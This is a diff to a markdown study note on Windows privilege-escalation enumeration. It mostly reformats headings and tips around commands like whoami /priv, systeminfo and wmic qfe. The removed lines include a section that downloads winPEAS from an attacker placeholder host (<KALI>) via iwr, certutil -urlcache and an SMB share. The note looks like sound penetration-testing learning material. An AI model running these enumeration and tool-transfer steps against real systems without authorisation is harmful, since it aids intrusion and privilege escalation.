@@ -8,17 +8,26 @@ aliases: [Windows Enumeration, WinPEAS, Windows Enum Methodology]
 Back to [[00 - Windows PrivEsc MOC]]
 
 > [!abstract] Principle
-> PrivEsc is an **enumeration problem**, not an exploitation problem. The vulnerability is almost always already there — you just have to find it. Be systematic, not random.
+> PrivEsc is an **enumeration problem**, not an exploitation problem. The vulnerability is almost always already there, you just have to find it. Be systematic, not random.
 
-## Phase 0 — Who am I & what can I do
+## Phase 0: Who Am I & What Can I Do
+
+Show the current user
 
 ```cmd
 whoami
+```
 
-:: ** PRIORITY ** token privileges (SeImpersonate etc.)
+Displays the current user's privileges
+
+```
 whoami /priv
+```
+> [!tip] If you see `SeImpersonatePrivilege`, `SeAssignPrimaryTokenPrivilege`, `SeBackupPrivilege`, `SeRestorePrivilege`, `SeTakeOwnershipPrivilege`, or `SeDebugPrivilege` **Enabled**, jump to [[03 - Token Privileges Overview]].
 
-:: group memberships (is user in a special group?)
+Show group memberships (is user in a special group?)
+
+```
 whoami /groups
 
 whoami /all
@@ -28,9 +37,7 @@ echo %username%
 :: groups, last logon, password info
 net user %username%
 ```
-> [!tip] `whoami /priv` is the single most important command. If you see `SeImpersonatePrivilege`, `SeAssignPrimaryTokenPrivilege`, `SeBackupPrivilege`, `SeRestorePrivilege`, `SeTakeOwnershipPrivilege`, or `SeDebugPrivilege` **Enabled**, jump to [[03 - Token Privileges Overview]].
-
-## Phase 1 — System information
+## Phase 1: System information
 
 ```cmd
 :: OS, build, hotfixes, arch
@@ -43,7 +50,7 @@ systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
 :: patches installed
 wmic qfe get Caption,Description,HotFixID,InstalledOn
 
-:: x86 vs AMD64
+:: Identify machine architecture
 echo %PROCESSOR_ARCHITECTURE%
 ```
 > [!note] Save `systeminfo` output — you feed OS version + hotfixes into kernel-exploit suggesters. See [[05 - Scheduled Tasks Startup and Kernel]].
@@ -83,7 +90,7 @@ netstat -ano | findstr LISTENING
 ```
 > [!tip] A service bound to `127.0.0.1` only (not reachable externally) is a classic local-privesc target — think local DB, admin panel.
 
-## Phase 4 — Services (huge category)
+## Phase 4 — Services
 
 ```cmd
 :: List running services
@@ -170,19 +177,6 @@ reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 | **Seatbelt** | C#, deep host survey | `Seatbelt.exe -group=all` |
 | **Sherlock / Watson** | Missing-patch → kernel exploits | PowerShell |
 | **accesschk.exe** | Object permissions (Sysinternals) | see Phase 4 |
-
-### Transfer tools to target
-```powershell
-:: PowerShell download
-iwr -uri http://<KALI>/winPEASx64.exe -outfile wp.exe
-
-:: certutil
-certutil -urlcache -f http://<KALI>/winPEASx64.exe wp.exe
-
-:: SMB (host share from kali: impacket-smbserver share . -smb2support)
-copy \\<KALI>\share\winPEASx64.exe .
-```
-> [!tip] winPEAS highlights findings in **red/yellow** = high interest. Cross-reference each against the category notes.
 
 ## :LiCircleCheck: Enumeration checklist
 
